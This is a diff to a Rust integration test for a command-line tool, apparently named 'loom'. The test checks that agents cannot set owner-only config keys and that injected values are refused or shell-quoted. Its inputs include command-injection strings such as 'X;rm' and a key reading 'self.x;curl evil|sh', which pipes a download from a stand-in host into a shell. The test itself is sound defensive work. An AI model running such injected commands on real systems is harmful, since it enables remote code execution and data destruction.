@@ -1363,8 +1363,11 @@ fn a_fresh_machine_gets_its_config_from_discovery_and_agents_cant_change_the_own
         let out = fresh(&["config", "set", key, value], true);
         assert_eq!(out.status.code(), Some(3), "{key} is the owner's");
     }
-    let quoted = String::from_utf8_lossy(&fresh(&["config", "set", "work.prefix", "X;rm"], true).stderr).to_string();
-    assert!(quoted.contains("loom config set 'work.prefix' 'X;rm'"), "the owner's command is quoted: {quoted}");
+    let refused = fresh(&["config", "set", "review.external.command", "\"x;rm\""], true);
+    let quoted = String::from_utf8_lossy(&refused.stderr).to_string();
+    assert!(quoted.contains(r#"loom config set 'review.external.command' '"x;rm"'"#), "the owner's command is quoted: {quoted}");
+    let key = String::from_utf8_lossy(&fresh(&["config", "set", "work.prefix", "X;rm"], true).stderr).to_string();
+    assert!(key.contains("a key is a letter, then letters or digits"), "a prefix that can't be a key is refused: {key}");
     assert_eq!(fresh(&["config", "set", "self.x;curl evil|sh", "1"], true).status.code(), Some(2), "not a key");
     assert!(fresh(&["config", "set", "gh.repos.web", "widgets-web"], true).status.success(), "repos are anyone's");
     assert!(fresh(&["config", "set", "search.exclude", "[\"**/private/**\"]"], true).status.success());
